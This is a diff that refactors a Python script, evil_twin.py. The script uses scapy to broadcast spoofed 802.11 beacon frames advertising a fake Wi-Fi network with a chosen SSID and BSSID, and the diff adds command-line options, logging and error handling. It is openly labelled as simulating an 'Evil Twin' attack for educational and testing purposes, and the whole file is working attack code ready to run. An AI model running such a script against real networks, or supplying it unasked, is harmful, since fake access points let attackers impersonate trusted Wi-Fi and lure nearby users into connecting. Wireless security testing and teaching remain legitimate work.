@@ -1,63 +1,115 @@
 #!/usr/bin/env python3
 
-# evil_twin.py
-#
-# Description:
-# This script broadcasts 802.11 beacon frames to create a fake Wi-Fi hotspot,
-# simulating an "Evil Twin" attack for educational purposes. It requires root
-# privileges to run and uses the scapy library to craft and send the packets.
-#
-# Usage:
-# sudo python3 evil_twin.py
+"""
+Evil Twin Access Point Simulator
+================================
 
-from scapy.all import *
+Description:
+This script broadcasts 802.11 beacon frames to create a fake Wi-Fi hotspot,
+simulating an "Evil Twin" attack for educational and testing purposes.
+It requires root privileges to run and uses the scapy library.
 
-def main():
+Usage:
+sudo python3 evil_twin.py -i <interface> -s <ssid> -b <bssid>
+"""
+
+import argparse
+import logging
+import sys
+from typing import Optional
+
+# Prevent scapy from printing warnings on import if IPv6 routes are missing
+logging.getLogger("scapy.runtime").setLevel(logging.ERROR)
+try:
+    from scapy.all import Dot11, Dot11Beacon, Dot11Elt, RadioTap, sendp
+except ImportError:
+    print("Error: The 'scapy' library is not installed. Run 'pip install scapy'.", file=sys.stderr)
+    sys.exit(1)
+
+# Configure script logging
+logging.basicConfig(
+    level=logging.INFO,
+    format="%(asctime)s [%(levelname)s] %(message)s",
+    datefmt="%Y-%m-%d %H:%M:%S"
+)
+logger = logging.getLogger(__name__)
+
+def parse_args() -> argparse.Namespace:
+    """Parses command-line arguments."""
+    parser = argparse.ArgumentParser(description="Broadcast fake 802.11 beacon frames.")
+    parser.add_argument(
+        "-i", "--interface",
+        type=str,
+        default="en0",
+        help="Network interface to use (must support monitor mode or frame injection on your OS)."
+    )
+    parser.add_argument(
+        "-s", "--ssid",
+        type=str,
+        default="FINISTERRA_5G",
+        help="The SSID (name) of the fake Wi-Fi network."
+    )
+    parser.add_argument(
+        "-b", "--bssid",
+        type=str,
+        default="00:11:22:33:44:55",
+        help="A fake BSSID (MAC address) for the access point."
+    )
+    parser.add_argument(
+        "-t", "--interval",
+        type=float,
+        default=0.1,
+        help="Time interval between beacon broadcasts in seconds (default: 0.1)."
+    )
+    return parser.parse_args()
+
+def construct_beacon_frame(ssid: str, bssid: str) -> RadioTap:
     """
-    Broadcasts fake Wi-Fi beacon frames.
+    Constructs an 802.11 beacon frame.
+
+    Args:
+        ssid: The name of the network.
+        bssid: The MAC address of the access point.
+
+    Returns:
+        The constructed RadioTap packet containing the beacon frame.
     """
-    # --- Configuration ---
-    # Network interface to use. Must be in monitor mode for some cards.
-    # On macOS, 'en0' can often broadcast without special modes.
-    iface = "en0"
-
-    # The SSID (name) of the fake Wi-Fi network.
-    ssid = "FINISTERRA_5G"
-
-    # A fake BSSID (MAC address) for the access point.
-    bssid = "00:11:22:33:44:55"
-
-    # --- Frame Construction ---
-    # 802.11 Beacon frame.
-    # type=0: Management Frame
-    # subtype=8: Beacon
+    # 802.11 Beacon frame (Management Frame, subtype 8)
     dot11 = Dot11(type=0, subtype=8, addr1="ff:ff:ff:ff:ff:ff", addr2=bssid, addr3=bssid)
 
-    # Beacon layer with default capabilities. 'ESS' is for infrastructure mode.
+    # Beacon layer (Infrastructure mode)
     beacon = Dot11Beacon()
 
-    # Information Element for the SSID.
+    # Information Element for the SSID
     essid = Dot11Elt(ID="SSID", info=ssid, len=len(ssid))
 
-    # Stack the layers to create the final frame.
-    # RadioTap is a common header for injecting 802.11 frames.
-    frame = RadioTap() / dot11 / beacon / essid
+    # Stack the layers
+    return RadioTap() / dot11 / beacon / essid
 
-    # --- Broadcasting ---
-    print(f"Broadcasting beacon frames for SSID '{ssid}' on interface '{iface}'...")
-    print("Press Ctrl+C to stop.")
+def main() -> None:
+    """Main execution function."""
+    args = parse_args()
+
+    frame = construct_beacon_frame(args.ssid, args.bssid)
+
+    logger.info(f"Interface : {args.interface}")
+    logger.info(f"SSID      : '{args.ssid}'")
+    logger.info(f"BSSID     : {args.bssid}")
+    logger.info(f"Interval  : {args.interval}s")
+    logger.info("Broadcasting beacon frames... Press Ctrl+C to stop.")
 
     try:
-        # Send the frame repeatedly.
-        # sendp sends packets at Layer 2.
-        # inter=0.1 sends a packet every 100ms, typical for beacons.
-        # loop=1 sends indefinitely.
-        sendp(frame, iface=iface, inter=0.1, loop=1, verbose=0)
+        # sendp sends packets at Layer 2. loop=1 sends indefinitely.
+        sendp(frame, iface=args.interface, inter=args.interval, loop=1, verbose=0)
+    except PermissionError:
+        logger.error("Permission denied. Ensure you are running the script with sudo privileges.")
     except KeyboardInterrupt:
-        print("\nStopped.")
+        logger.info("\nBroadcast stopped by user.")
+    except OSError as e:
+        logger.error(f"Network error: {e}. Check if the interface '{args.interface}' exists and supports frame injection.")
     except Exception as e:
-        print(f"An error occurred: {e}")
-        print("Ensure you are running the script with sudo privileges.")
+        logger.error(f"An unexpected error occurred: {e}")
+        logger.error("Ensure you are running the script with sudo privileges.")
 
 if __name__ == "__main__":
     main()
